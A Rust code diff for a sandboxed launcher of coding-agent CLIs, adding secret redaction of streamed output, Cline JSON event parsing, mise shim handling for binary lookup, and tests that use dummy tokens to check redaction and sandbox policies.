     let launch_summary = match (short_model.is_empty(), dir_label.is_empty()) {
         (true, _) => dir_label.clone(),
         (false, true) => short_model.to_string(),
@@ -1322,8 +2650,14 @@ pub async fn dispatch_cli_turn_with_runner(
         })
         .await;
 
-    let stdout = child.stdout.take().expect("piped stdout");
-    let stderr = child.stderr.take().expect("piped stderr");
+    let stdout = child
+        .stdout
+        .take()
+        .ok_or_else(|| anyhow::anyhow!("`{runtime}` child stdout pipe unavailable after spawn"))?;
+    let stderr = child
+        .stderr
+        .take()
+        .ok_or_else(|| anyhow::anyhow!("`{runtime}` child stderr pipe unavailable after spawn"))?;
 
     // Drain stderr concurrently so verbose CLIs (>64 KiB stderr) never deadlock the pipe,
     // and emit structured `WardenEgressBlocked` events when Warden blocks an outbound host.
@@ -1336,7 +2670,9 @@ pub async fn dispatch_cli_turn_with_runner(
             if let Some(host) = parse_warden_egress_blocked_line(&line)
                 && seen_blocked_hosts.insert(host.clone())
             {
-                let _ = tx_stderr.send(TurnEvent::WardenEgressBlocked { host }).await;
+                let _ = tx_stderr
+                    .send(TurnEvent::WardenEgressBlocked { host })
+                    .await;
             }
             err_buf.push_str(&line);
             err_buf.push('\n');
@@ -1350,6 +2686,7 @@ pub async fn dispatch_cli_turn_with_runner(
     let mut streamed_partial_deltas = false;
     let mut was_cancelled = false;
 
+    let mut last_session_id: Option<String> = None;
     if json_stream_mode {
         let mut out_lines = BufReader::new(stdout).lines();
         loop {
@@ -1374,6 +2711,13 @@ pub async fn dispatch_cli_turn_with_runner(
             for ev in emitted {
                 if let TurnEvent::AskQuestion(ref card) = ev {
                     captured_ask_prompt = Some(card.prompt.clone());
+                }
+                if let TurnEvent::SessionId(ref sid) = ev {
+                    let sid = sid.trim().to_string();
+                    if last_session_id.as_deref() == Some(sid.as_str()) {
+                        continue;
+                    }
+                    last_session_id = Some(sid);
                 }
                 let _ = tx.send(ev).await;
             }
@@ -1400,14 +2744,14 @@ pub async fn dispatch_cli_turn_with_runner(
                 break;
             }
             pending.extend_from_slice(&raw_buf[..n]);
-            let chunk = drain_valid_utf8_prefix(&mut pending);
+            let chunk = redact_secrets(&drain_valid_utf8_prefix(&mut pending));
             if !chunk.is_empty() {
                 full_text.push_str(&chunk);
                 let _ = tx.send(TurnEvent::Delta(chunk)).await;
             }
         }
         if !pending.is_empty() {
-            let tail = String::from_utf8_lossy(&pending).into_owned();
+            let tail = redact_secrets(&String::from_utf8_lossy(&pending));
             if !tail.is_empty() {
                 full_text.push_str(&tail);
                 let _ = tx.send(TurnEvent::Delta(tail)).await;
@@ -1438,7 +2782,7 @@ pub async fn dispatch_cli_turn_with_runner(
     }
 
     drop(child_stdin);
-    let err_buf = stderr_task.await.unwrap_or_default();
+    let err_buf = redact_secrets(&stderr_task.await.unwrap_or_default());
 
     let status = tokio::select! {
         biased;
@@ -1469,19 +2813,27 @@ pub async fn dispatch_cli_turn_with_runner(
             })
             .await;
     }
-    let _ = tx
-        .send(TurnEvent::ToolFinished {
-            name: runtime.to_string(),
-            ok: status.success(),
-            summary: format!("Finished `{runtime}` ({model}) in {dir_label}"),
-        })
-        .await;
-    if !status.success() {
-        let detail = resolve_cli_error_detail(
-            last_json_error.as_deref(),
-            &err_buf,
-            Some(&full_text),
-        );
+    if status.success() {
+        let _ = tx
+            .send(TurnEvent::ToolFinished {
+                name: runtime.to_string(),
+                ok: true,
+                summary: format!("Finished `{runtime}` ({model}) in {dir_label}"),
+            })
+            .await;
+    } else {
+        let detail =
+            resolve_cli_error_detail(last_json_error.as_deref(), &err_buf, Some(&full_text));
+        if resume_session.is_some() && is_expired_session_error(&detail) {
+            anyhow::bail!("`{runtime}` exited with {:?}: {detail}", status.code());
+        }
+        let _ = tx
+            .send(TurnEvent::ToolFinished {
+                name: runtime.to_string(),
+                ok: false,
+                summary: format!("Finished `{runtime}` ({model}) in {dir_label}"),
+            })
+            .await;
         anyhow::bail!("`{runtime}` exited with {:?}: {detail}", status.code());
     }
     if full_text.trim().is_empty() {
@@ -1496,11 +2848,11 @@ pub async fn dispatch_cli_turn_with_runner(
         }
     }
 
-    let trimmed = full_text.trim_end().to_string();
+    let trimmed = redact_secrets(full_text.trim_end());
     let _ = tx
         .send(TurnEvent::Finished {
             full_text: trimmed.clone(),
-            model: format!("{runtime}/{model}"),
+            model: format_runtime_model(runtime, model),
         })
         .await;
     Ok(trimmed)
@@ -1864,8 +3216,20 @@ pub fn append_permission_flags(
             }
         }
         PermissionFlagStyle::Kiro => {
-            if matches!(mode, PermissionMode::AutoAcceptEdits | PermissionMode::FullAccess) {
+            if matches!(
+                mode,
+                PermissionMode::AutoAcceptEdits | PermissionMode::FullAccess
+            ) {
                 args.push("--trust-all-tools".into());
+            }
+        }
+        PermissionFlagStyle::Cline => {
+            // `--act` avoids Cline's yolo/background prompt (and its `submit_and_exit`
+            // loop) while still auto-approving tools in non-interactive runs.
+            if matches!(mode, PermissionMode::Plan) {
+                args.push("--plan".into());
+            } else {
+                args.push("--act".into());
             }
         }
         PermissionFlagStyle::None => {}
@@ -1890,56 +3254,175 @@ fn is_executable_file(path: &Path) -> bool {
     }
 }
 
-type PathBinCacheMap = HashMap<(String, String), Option<PathBuf>>;
-type RuntimeMountCacheMap = HashMap<(String, PathBuf), Vec<PathBuf>>;
+const MOUNT_RESOLUTION_TTL: Duration = Duration::from_secs(30);
+const MAX_RUNTIME_MOUNT_CACHE_ENTRIES: usize = 256;
 
-static PATH_BIN_CACHE: LazyLock<RwLock<PathBinCacheMap>> =
-    LazyLock::new(|| RwLock::new(HashMap::new()));
+#[derive(Clone)]
+struct CachedRuntimeReadMounts {
+    paths: Vec<PathBuf>,
+    at: Instant,
+}
+
+type RuntimeMountCacheMap = HashMap<(String, PathBuf, String), CachedRuntimeReadMounts>;
 
 static RUNTIME_READ_MOUNTS_CACHE: LazyLock<RwLock<RuntimeMountCacheMap>> =
     LazyLock::new(|| RwLock::new(HashMap::new()));
 
-pub fn find_in_path(bin: &str) -> Option<PathBuf> {
-    let path_env = std::env::var("PATH").unwrap_or_default();
-    let cache_key = (path_env.clone(), bin.to_string());
-    if let Ok(cache) = PATH_BIN_CACHE.read()
-        && let Some(hit) = cache.get(&cache_key)
-    {
-        return hit.clone();
-    }
+fn runtime_mount_cache_key(
+    rt_lower: &str,
+    bin_path: &Path,
+    path_env: &str,
+) -> (String, PathBuf, String) {
+    (
+        rt_lower.to_string(),
+        bin_path.to_path_buf(),
+        path_env.to_string(),
+    )
+}
 
-    let found = find_in_path_uncached(bin, &path_env);
-    if let Ok(mut cache) = PATH_BIN_CACHE.write() {
-        if cache.len() >= 256 {
-            cache.clear();
-        }
-        cache.insert(cache_key, found.clone());
+/// Drop every cached runtime mount profile (used by tests and callers that changed the toolchain).
+pub fn clear_runtime_mount_cache() {
+    if let Ok(mut cache) = RUNTIME_READ_MOUNTS_CACHE.write() {
+        cache.clear();
     }
-    found
+}
+
+#[cfg(test)]
+static TEST_BIN_OVERRIDES: LazyLock<RwLock<HashMap<String, PathBuf>>> =
+    LazyLock::new(|| RwLock::new(HashMap::new()));
+
+pub fn find_in_path(bin: &str) -> Option<PathBuf> {
+    #[cfg(test)]
+    if let Ok(overrides) = TEST_BIN_OVERRIDES.read()
+        && let Some(path) = overrides.get(bin)
+    {
+        return Some(path.clone());
+    }
+    let path_env = std::env::var("PATH").unwrap_or_default();
+    find_in_path_uncached(bin, &path_env)
 }
 
 fn find_in_path_uncached(bin: &str, path_env: &str) -> Option<PathBuf> {
+    find_in_path_in(bin, path_env, dirs::home_dir().as_deref())
+}
+
+/// A mise shim is a symlink to `/usr/bin/mise`. It only works when invoked by its own filename
+/// before canonicalization; Quel canonicalizes the binary path for Warden, which turns the shim
+/// into `mise` and makes tool arguments such as `opencode run ...` look like `mise run ...`
+/// ("no tasks defined"). Stale shims also make uninstalled agents look present. Skip them and
+/// resolve the real tool binary instead.
+fn is_mise_shim_path(path: &Path) -> bool {
+    let text = path.to_string_lossy().replace('\\', "/");
+    if text.contains("/mise/shims/") || text.contains("/mise/command-wrappers/") {
+        return true;
+    }
+    std::fs::canonicalize(path)
+        .ok()
+        .and_then(|p| p.file_name().map(|n| n.to_os_string()))
+        .is_some_and(|name| name == "mise" || name == "mise.exe")
+}
+
+/// Find a real binary managed by mise under `~/.local/share/mise/installs`, without invoking
+/// `mise` or triggering lazy installs.
+fn find_mise_installed_binary(home: &Path, bin: &str) -> Option<PathBuf> {
+    let installs = home.join(".local/share/mise/installs");
+    let mut tools: Vec<PathBuf> = std::fs::read_dir(&installs)
+        .ok()?
+        .flatten()
+        .map(|e| e.path())
+        .filter(|p| {
+            let name = p
+                .file_name()
+                .map(|n| n.to_string_lossy().to_ascii_lowercase())
+                .unwrap_or_default();
+            let target = bin.to_ascii_lowercase();
+            name == target
+                || name.ends_with(&format!("-{target}"))
+                || name == format!("{target}-cli")
+        })
+        .collect();
+    tools.sort();
+    for tool_dir in tools {
+        let mut roots = Vec::new();
+        let latest = tool_dir.join("latest");
+        if latest.is_dir() {
+            roots.push(latest);
+        }
+        let mut versions: Vec<PathBuf> = std::fs::read_dir(&tool_dir)
+            .ok()
+            .into_iter()
+            .flatten()
+            .flatten()
+            .map(|e| e.path())
+            .filter(|p| p.is_dir() && p.file_name().is_some_and(|n| n != "latest"))
+            .collect();
+        versions.sort();
+        versions.reverse();
+        roots.extend(versions);
+        let direct_candidates = |root: &Path| -> Vec<PathBuf> {
+            vec![
+                root.join(bin),
+                root.join(format!("{bin}.exe")),
+                root.join("bin").join(bin),
+                root.join("bin").join(format!("{bin}.exe")),
+                root.join("node_modules").join(".bin").join(bin),
+            ]
+        };
+        for root in roots {
+            for candidate in direct_candidates(&root) {
+                if is_executable_file(&candidate) {
+                    return Some(candidate);
+                }
+            }
+            // Some mise backends unpack a tarball into one extra directory
+            // (e.g. `crush/<ver>/crush_<ver>_Linux_x86_64/crush`).
+            if let Ok(entries) = std::fs::read_dir(&root) {
+                let mut children: Vec<PathBuf> = entries
+                    .flatten()
+                    .map(|e| e.path())
+                    .filter(|p| p.is_dir())
+                    .collect();
+                children.sort();
+                for child in children {
+                    for candidate in direct_candidates(&child) {
+                        if is_executable_file(&candidate) {
+                            return Some(candidate);
+                        }
+                    }
+                }
+            }
+        }
+    }
+    None
+}
+
+fn find_in_path_in(bin: &str, path_env: &str, home: Option<&Path>) -> Option<PathBuf> {
+    let bin = bin.trim();
+    if bin.is_empty() {
+        return None;
+    }
+    let skip_mise_shims = bin != "mise" && bin != "mise.exe";
+    let accepts = |candidate: &Path| {
+        is_executable_file(candidate) && !(skip_mise_shims && is_mise_shim_path(candidate))
+    };
     if !path_env.is_empty() {
         for dir in std::env::split_paths(path_env) {
             let candidate = dir.join(bin);
-            if is_executable_file(&candidate) {
+            if accepts(&candidate) {
                 return Some(candidate);
             }
         }
     }
-    // Also check common user shim directories (mise, local bin, bun, cargo)
-    if let Some(home) = dirs::home_dir() {
-        let extra = [
-            home.join(".local/share/mise/shims"),
-            home.join(".local/bin"),
-            home.join(".bun/bin"),
-            home.join(".cargo/bin"),
-        ];
-        for dir in extra {
-            let candidate = dir.join(bin);
-            if is_executable_file(&candidate) {
+    // Fallback user bin directories when PATH is minimal (desktop launch / launchd / systemd).
+    if let Some(home) = home {
+        for rel in [".local/bin", ".bun/bin", ".cargo/bin"] {
+            let candidate = home.join(rel).join(bin);
+            if accepts(&candidate) {
                 return Some(candidate);
             }
+        }
+        if skip_mise_shims && let Some(candidate) = find_mise_installed_binary(home, bin) {
+            return Some(candidate);
         }
     }
     None
@@ -2100,10 +3583,37 @@ pub(crate) fn process_cli_stdout_line_with_partial(
             }
         }
     }
-    let mut chunk = line.to_string();
+    let mut chunk = redact_secrets(line);
     chunk.push('\n');
     full_text.push_str(&chunk);
     vec![TurnEvent::Delta(chunk)]
+}
+
+/// Redact secrets from every user-visible text field before a TurnEvent is
+/// emitted or returned to a caller.
+pub(crate) fn redact_turn_event(event: TurnEvent) -> TurnEvent {
+    match event {
+        TurnEvent::Delta(text) => TurnEvent::Delta(redact_secrets(&text)),
+        TurnEvent::Thinking(text) => TurnEvent::Thinking(redact_secrets(&text)),
+        TurnEvent::ToolStarted { name, summary } => TurnEvent::ToolStarted {
+            name: redact_secrets(&name),
+            summary: redact_secrets(&summary),
+        },
+        TurnEvent::ToolFinished { name, ok, summary } => TurnEvent::ToolFinished {
+            name: redact_secrets(&name),
+            ok,
+            summary: redact_secrets(&summary),
+        },
+        TurnEvent::Finished { full_text, model } => TurnEvent::Finished {
+            full_text: redact_secrets(&full_text),
+            model,
+        },
+        TurnEvent::Cancelled { partial_text } => TurnEvent::Cancelled {
+            partial_text: redact_secrets(&partial_text),
+        },
+        TurnEvent::Error(message) => TurnEvent::Error(redact_secrets(&message)),
+        other => other,
+    }
 }
 
 /// Resolve the most informative error detail on non-zero exit or empty CLI output, preferring
@@ -2141,9 +3651,7 @@ pub(crate) fn resolve_cli_error_detail(
             continue;
         }
         if trimmed.contains("resource limit exceeded: wall-clock timeout") {
-            resource_limit = Some(format!(
-                "Warden wall-clock timeout exceeded ({trimmed})."
-            ));
+            resource_limit = Some(format!("Warden wall-clock timeout exceeded ({trimmed})."));
             continue;
         }
         filtered_err.push(trimmed.to_string());
@@ -2152,10 +3660,7 @@ pub(crate) fn resolve_cli_error_detail(
         if blocked_hosts.is_empty() {
             return limit_msg;
         }
-        return format!(
-            "{limit_msg} Blocked hosts: {}",
-            blocked_hosts.join(", ")
-        );
+        return format!("{limit_msg} Blocked hosts: {}", blocked_hosts.join(", "));
     }
     if !filtered_err.is_empty() {
         return filtered_err.join("\n");
@@ -2173,12 +3678,118 @@ pub(crate) fn resolve_cli_error_detail(
     }
 }
 
+const CLI_TOOL_SUMMARY_POINTERS: &[&str] = &[
+    "/part/state/title",
+    "/part/state/input/command",
+    "/part/state/input/cmd",
+    "/part/state/input/filePath",
+    "/part/state/input/file_path",
+    "/part/state/input/path",
+    "/part/state/input/pattern",
+    "/part/state/input/query",
+    "/part/state/input/url",
+    "/input/command",
+    "/input/filePath",
+    "/input/file_path",
+    "/input/path",
+    "/input/pattern",
+    "/input/query",
+];
+
+/// Extract a useful tool argument from a CLI stream-json event. Empty values and values that
+/// merely repeat the tool name are skipped so UI rows never show `read · read`.
+fn extract_cli_tool_summary(val: &serde_json::Value, name: &str) -> String {
+    let tool_name = name.trim();
+    for ptr in CLI_TOOL_SUMMARY_POINTERS {
+        if let Some(raw) = val.pointer(ptr).and_then(|v| v.as_str()) {
+            let trimmed = raw.trim();
+            if !trimmed.is_empty() && !trimmed.eq_ignore_ascii_case(tool_name) {
+                return trimmed.chars().take(72).collect();
+            }
+        }
+    }
+    String::new()
+}
+
+/// Parse one structured CLI stream JSON line into live events.
+pub fn parse_stream_json_line(val: &serde_json::Value) -> Option<Vec<TurnEvent>> {
+    parse_cli_stream_json_events(val)
+}
+
 /// Parse structured NDJSON streaming lines from `opencode run --format json`,
 /// `claude --output-format stream-json`, `codex exec --json`, and `gemini --output-format stream-json`
 /// into live Thinking, ToolStarted, ToolFinished, and Delta events.
 pub fn parse_cli_stream_json_events(val: &serde_json::Value) -> Option<Vec<TurnEvent>> {
+    parse_cli_stream_json_events_raw(val)
+        .map(|events| events.into_iter().map(redact_turn_event).collect())
+}
+
+fn cline_tool_input_summary(input: &serde_json::Value) -> String {
+    let raw = if let Some(s) = input.as_str() {
+        s.to_string()
+    } else if let Some(s) = input
+        .get("commands")
+        .and_then(|v| v.as_array())
+        .and_then(|a| a.first())
+        .and_then(|v| v.as_str())
+        .or_else(|| {
+            input
+                .get("files")
+                .and_then(|v| v.as_array())
+                .and_then(|a| a.first())
+                .and_then(|v| v.get("path"))
+                .and_then(|v| v.as_str())
+        })
+        .or_else(|| input.get("path").and_then(|v| v.as_str()))
+        .or_else(|| input.get("command").and_then(|v| v.as_str()))
+        .or_else(|| input.get("prompt").and_then(|v| v.as_str()))
+        .or_else(|| input.get("query").and_then(|v| v.as_str()))
+        .or_else(|| input.get("url").and_then(|v| v.as_str()))
+    {
+        s.to_string()
+    } else if input.is_null() {
+        String::new()
+    } else {
+        input.to_string()
+    };
+    raw.trim().chars().take(72).collect()
+}
+
+fn cline_tool_output_summary(output: &serde_json::Value) -> String {
+    if let Some(arr) = output.as_array() {
+        for item in arr {
+            for key in ["result", "query"] {
+                if let Some(s) = item.get(key).and_then(|v| v.as_str()) {
+                    let line = s.lines().map(str::trim).find(|l| !l.is_empty()).unwrap_or("");
+                    if !line.is_empty() {
+                        return line.chars().take(72).collect();
+                    }
+                }
+            }
+        }
+        return String::new();
+    }
+    if let Some(s) = output.as_str() {
+        let line = s.lines().map(str::trim).find(|l| !l.is_empty()).unwrap_or("");
+        return line.chars().take(72).collect();
+    }
+    String::new()
+}
+
+fn parse_cli_stream_json_events_raw(val: &serde_json::Value) -> Option<Vec<TurnEvent>> {
     let mut events = Vec::new();
     let kind = val.get("type").and_then(|t| t.as_str()).unwrap_or("");
+    if let Some(sid) = val
+        .get("sessionID")
+        .or_else(|| val.get("session_id"))
+        .or_else(|| val.pointer("/part/sessionID"))
+        .or_else(|| val.pointer("/part/session_id"))
+        .and_then(|v| v.as_str())
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+    {
+        events.push(TurnEvent::SessionId(sid.to_string()));
+    }
 
     match kind {
         // OpenCode `--format json` events (`reasoning`, `tool_use`, `text`, `step_start`, `step_finish`)
@@ -2209,16 +3820,7 @@ pub fn parse_cli_stream_json_events(val: &serde_json::Value) -> Option<Vec<TurnE
                 .and_then(|v| v.as_str())
                 .unwrap_or("running");
             let ask_card = extract_ask_card_from_tool_use(&name, val);
-            let mut summary = val
-                .pointer("/part/state/title")
-                .or_else(|| val.pointer("/part/state/input/command"))
-                .or_else(|| val.pointer("/part/state/input/filePath"))
-                .or_else(|| val.pointer("/input/command"))
-                .and_then(|v| v.as_str())
-                .unwrap_or("")
-                .chars()
-                .take(72)
-                .collect::<String>();
+            let mut summary = extract_cli_tool_summary(val, &name);
             if summary.is_empty()
                 && let Some(ref card) = ask_card
             {
@@ -2344,16 +3946,7 @@ pub fn parse_cli_stream_json_events(val: &serde_json::Value) -> Option<Vec<TurnE
                                 .unwrap_or("tool")
                                 .to_string();
                             let ask_card = extract_ask_card_from_tool_use(&name, b);
-                            let mut summary: String = b
-                                .pointer("/input/command")
-                                .or_else(|| b.pointer("/input/file_path"))
-                                .or_else(|| b.pointer("/input/path"))
-                                .or_else(|| b.pointer("/input/query"))
-                                .and_then(|v| v.as_str())
-                                .unwrap_or("")
-                                .chars()
-                                .take(72)
-                                .collect();
+                            let mut summary = extract_cli_tool_summary(b, &name);
                             if summary.is_empty()
                                 && let Some(ref card) = ask_card
                             {
@@ -2415,9 +4008,84 @@ pub fn parse_cli_stream_json_events(val: &serde_json::Value) -> Option<Vec<TurnE
             }
             Some(events)
         }
+        // Cline `--json` NDJSON events (`agent_event` with content/tool updates)
+        "agent_event" => {
+            let null = serde_json::Value::Null;
+            let ev = val.get("event").unwrap_or(&null);
+            let etype = ev.get("type").and_then(|v| v.as_str()).unwrap_or("");
+            match etype {
+                "content_start" => {
+                    match ev.get("contentType").and_then(|v| v.as_str()).unwrap_or("") {
+                        "reasoning" => {
+                            if let Some(t) = ev
+                                .get("reasoning")
+                                .or_else(|| ev.get("text"))
+                                .and_then(|v| v.as_str())
+                                && !t.is_empty()
+                            {
+                                events.push(TurnEvent::Thinking(t.to_string()));
+                            }
+                        }
+                        "text" => {
+                            if let Some(t) = ev.get("text").and_then(|v| v.as_str())
+                                && !t.is_empty()
+                            {
+                                events.push(TurnEvent::Delta(t.to_string()));
+                            }
+                        }
+                        "tool" => {
+                            let name = ev
+                                .get("toolName")
+                                .and_then(|v| v.as_str())
+                                .unwrap_or("tool")
+                                .to_string();
+                            let summary = cline_tool_input_summary(ev.get("input").unwrap_or(&null));
+                            events.push(TurnEvent::ToolStarted { name, summary });
+                        }
+                        _ => {}
+                    }
+                }
+                "content_end" => {
+                    if ev.get("contentType").and_then(|v| v.as_str()) == Some("tool") {
+                        let name = ev
+                            .get("toolName")
+                            .and_then(|v| v.as_str())
+                            .unwrap_or("tool")
+                            .to_string();
+                        let output = ev.get("output").unwrap_or(&null);
+                        let ok = output
+                            .as_array()
+                            .map(|arr| {
+                                arr.iter().all(|item| {
+                                    item.get("success")
+                                        .and_then(|v| v.as_bool())
+                                        .unwrap_or(true)
+                                })
+                            })
+                            .unwrap_or(true);
+                        let summary = cline_tool_output_summary(output);
+                        events.push(TurnEvent::ToolFinished { name, ok, summary });
+                    }
+                    // `content_end` repeats full text/reasoning already streamed via
+                    // `content_start` deltas; ignore it to avoid duplicate replies.
+                }
+                "error" => {
+                    let msg = ev
+                        .pointer("/error/message")
+                        .or_else(|| ev.get("message"))
+                        .or_else(|| ev.get("error"))
+                        .and_then(|v| v.as_str())
+                        .unwrap_or("Cline reported an error")
+                        .to_string();
+                    events.push(TurnEvent::Error(msg));
+                }
+                _ => {}
+            }
+            Some(events)
+        }
         // Gemini / Claude final result or metadata events to consume quietly
         "step_start" | "step_finish" | "system" | "init" | "turn.started" | "turn.completed"
-        | "thread.started" => Some(events),
+        | "thread.started" | "hook_event" | "run_result" => Some(events),
         "result" => {
             if let Some(res) = val.get("result").and_then(|v| v.as_str())
                 && !res.is_empty()
@@ -2426,7 +4094,13 @@ pub fn parse_cli_stream_json_events(val: &serde_json::Value) -> Option<Vec<TurnE
             }
             Some(events)
         }
-        _ => None,
+        _ => {
+            if events.is_empty() {
+                None
+            } else {
+                Some(events)
+            }
+        }
     }
 }
 
@@ -2565,6 +4239,51 @@ mod sandbox_tests {
 
     #[cfg(unix)]
     #[test]
+    fn find_in_path_skips_stale_mise_shims_and_resolves_real_binaries() {
+        use std::os::unix::fs::PermissionsExt;
+        let base = tmp_worktree();
+        let home = base.join("home");
+        let shim_dir = home.join(".local/share/mise/shims");
+        let local_bin = home.join(".local/bin");
+        std::fs::create_dir_all(&shim_dir).unwrap();
+        std::fs::create_dir_all(&local_bin).unwrap();
+        let fake_mise = base.join("mise");
+        std::fs::write(&fake_mise, "#!/bin/sh\nexit 0\n").unwrap();
+        std::fs::set_permissions(&fake_mise, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let real_opencode = local_bin.join("opencode");
+        std::fs::write(&real_opencode, "#!/bin/sh\necho ok\n").unwrap();
+        std::fs::set_permissions(&real_opencode, std::fs::Permissions::from_mode(0o755)).unwrap();
+        std::os::unix::fs::symlink(&fake_mise, shim_dir.join("opencode")).unwrap();
+        std::os::unix::fs::symlink(&fake_mise, shim_dir.join("codex")).unwrap();
+
+        // Stale shim first on PATH must be skipped, then the real binary is found.
+        let path = std::env::join_paths([shim_dir.as_path(), local_bin.as_path()])
+            .unwrap()
+            .to_string_lossy()
+            .into_owned();
+        assert_eq!(
+            find_in_path_in("opencode", &path, Some(&home)),
+            Some(real_opencode)
+        );
+        // A shim with no installed tool must not report the agent as installed.
+        assert_eq!(find_in_path_in("codex", &path, Some(&home)), None);
+
+        // Real mise-installed tool is used when only the shim is on PATH.
+        let claude_dir = home.join(".local/share/mise/installs/claude/latest");
+        std::fs::create_dir_all(&claude_dir).unwrap();
+        let claude = claude_dir.join("claude");
+        std::fs::write(&claude, "#!/bin/sh\necho claude\n").unwrap();
+        std::fs::set_permissions(&claude, std::fs::Permissions::from_mode(0o755)).unwrap();
+        std::os::unix::fs::symlink(&fake_mise, shim_dir.join("claude")).unwrap();
+        assert_eq!(
+            find_in_path_in("claude", &shim_dir.to_string_lossy(), Some(&home)),
+            Some(claude)
+        );
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    #[cfg(unix)]
+    #[test]
     fn build_launch_command_canonicalizes_mise_symlinks_and_all_mount_paths() {
         let wt = tmp_worktree();
         let real_dir = wt.join("installs/opencode/1.0.0");
@@ -2624,7 +4343,10 @@ mod sandbox_tests {
             }
         }
 
-        assert_eq!(command.first().map(String::as_str), Some(canonical_bin.to_string_lossy().as_ref()));
+        assert_eq!(
+            command.first().map(String::as_str),
+            Some(canonical_bin.to_string_lossy().as_ref())
+        );
         assert!(!command[0].contains("latest"));
 
         let home = dirs::home_dir();
@@ -2808,11 +4530,21 @@ mod sandbox_tests {
     #[test]
     fn sandbox_never_mounts_dbus_socket_or_exposes_dbus_env() {
         let wt = tmp_worktree();
-        for rt in ["claude", "codex", "gemini", "agy", "opencode", "kiro-cli", "devin"] {
+        for rt in [
+            "claude", "codex", "gemini", "agy", "opencode", "kiro-cli", "devin",
+        ] {
             let mut spec = coder_policy(&wt);
-            apply_runtime_profile(rt, Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
+            apply_runtime_profile(
+                rt,
+                Path::new("/usr/bin/env"),
+                SandboxNetworkMode::Strict,
+                &mut spec,
+            );
             assert!(
-                !spec.allow_env.iter().any(|e| e == "DBUS_SESSION_BUS_ADDRESS"),
+                !spec
+                    .allow_env
+                    .iter()
+                    .any(|e| e == "DBUS_SESSION_BUS_ADDRESS"),
                 "{rt} must never expose DBUS_SESSION_BUS_ADDRESS inside bwrap"
             );
             assert!(
@@ -2837,7 +4569,12 @@ mod sandbox_tests {
             "-m".into(),
             "anthropic/claude-sonnet-4-6".into(),
         ];
-        apply_runtime_profile("opencode", Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
+        apply_runtime_profile(
+            "opencode",
+            Path::new("/usr/bin/env"),
+            SandboxNetworkMode::Strict,
+            &mut spec,
+        );
         assert!(spec.allow_hosts.iter().any(|h| h == "api.anthropic.com"));
         assert!(spec.allow_env.iter().any(|e| e == "ANTHROPIC_API_KEY"));
         assert!(
@@ -2865,7 +4602,11 @@ mod sandbox_tests {
         let mut gemini_args = Vec::new();
         append_permission_flags("gemini", PermissionMode::Manual, None, &mut gemini_args);
         assert!(!gemini_args.iter().any(|a| a == "auto_edit"));
-        assert!(gemini_args.windows(2).any(|w| w == ["--approval-mode", "default"]));
+        assert!(
+            gemini_args
+                .windows(2)
+                .any(|w| w == ["--approval-mode", "default"])
+        );
     }
 
     #[test]
@@ -2917,7 +4658,12 @@ mod sandbox_tests {
             ),
         ] {
             let mut spec = coder_policy(&wt);
-            apply_runtime_profile(rt, Path::new("/usr/bin/env"), SandboxNetworkMode::Strict, &mut spec);
+            apply_runtime_profile(
+                rt,
+                Path::new("/usr/bin/env"),
+                SandboxNetworkMode::Strict,
+                &mut spec,
+            );
             for h in expected_hosts {
                 assert!(
                     spec.allow_hosts.iter().any(|x| x == h),
@@ -2925,7 +4671,10 @@ mod sandbox_tests {
                 );
             }
             assert!(
-                !spec.allow_env.iter().any(|e| e == "DBUS_SESSION_BUS_ADDRESS"),
+                !spec
+                    .allow_env
+                    .iter()
+                    .any(|e| e == "DBUS_SESSION_BUS_ADDRESS"),
                 "{rt} must not expose DBUS_SESSION_BUS_ADDRESS"
             );
             let yaml = spec.to_yaml();
@@ -2937,10 +4686,88 @@ mod sandbox_tests {
     }
 
     #[test]
+    fn streaming_output_redacts_secrets_in_delta_thinking_and_tool_finished() {
+        let secrets = [
+            "sk-secret123",
+            "ghp_secret456",
+            "AKIAABCDEFGHIJKLMNOP",
+            "hf_secret789",
+            "tok_secretxyz",
+            "abc123",
+            "hunter2",
+            "key456",
+        ];
+        let text = serde_json::json!({
+            "type": "text",
+            "part": {"text": "sk-secret123 ghp_secret456 AKIAABCDEFGHIJKLMNOP hf_secret789 Bearer tok_secretxyz token=abc123 password=hunter2 api_key=key456"}
+        });
+        let evs = parse_cli_stream_json_events(&text).expect("text events");
+        let rendered = format!("{evs:?}");
+        for secret in secrets {
+            assert!(
+                !rendered.contains(secret),
+                "stream delta leaked `{secret}`: {rendered}"
+            );
+        }
+        assert!(rendered.contains("[REDACTED]"));
+
+        let thinking = serde_json::json!({
+            "type": "stream_event",
+            "event": {"type": "content_block_delta", "delta": {"type": "thinking_delta", "thinking": "hf_thinking_secret token=thinkval"}}
+        });
+        let evs = parse_cli_stream_json_events(&thinking).expect("thinking events");
+        let rendered = format!("{evs:?}");
+        assert!(!rendered.contains("hf_thinking_secret"), "{rendered}");
+        assert!(!rendered.contains("thinkval"), "{rendered}");
+
+        let tool = serde_json::json!({
+            "type": "tool_use",
+            "part": {"tool": "bash", "state": {"status": "completed", "input": {"command": "echo token=toolsecret123"}}}
+        });
+        let evs = parse_cli_stream_json_events(&tool).expect("tool events");
+        let rendered = format!("{evs:?}");
+        assert!(
+            !rendered.contains("toolsecret123"),
+            "tool summary leaked: {rendered}"
+        );
+        assert!(rendered.contains("[REDACTED]"));
+
+        let mut full_text = String::new();
+        let mut last_err = None;
+        let evs = process_cli_stdout_line(
+            "plain output Bearer plainsecret ghp_plain123",
+            false,
+            &mut full_text,
+            &mut last_err,
+        );
+        let rendered = format!("{evs:?}");
+        assert!(!rendered.contains("plainsecret"), "{rendered}");
+        assert!(!rendered.contains("ghp_plain123"), "{rendered}");
+        assert!(!full_text.contains("plainsecret"), "{full_text}");
+        assert!(full_text.contains("[REDACTED]"));
+    }
+
+    #[test]
+    fn bedrock_default_env_excludes_long_lived_aws_keys() {
+        let default_env = bedrock_env_allowlist(false);
+        assert!(!default_env.contains(&"AWS_ACCESS_KEY_ID"));
+        assert!(!default_env.contains(&"AWS_SECRET_ACCESS_KEY"));
+        assert!(default_env.contains(&"AWS_SESSION_TOKEN"));
+        let opt_in = bedrock_env_allowlist(true);
+        assert!(opt_in.contains(&"AWS_ACCESS_KEY_ID"));
+        assert!(opt_in.contains(&"AWS_SECRET_ACCESS_KEY"));
+    }
+
+    #[test]
     fn opencode_removes_loopback_host_and_sets_no_proxy_env() {
         let wt = tmp_worktree();
         let mut spec = coder_policy(&wt);
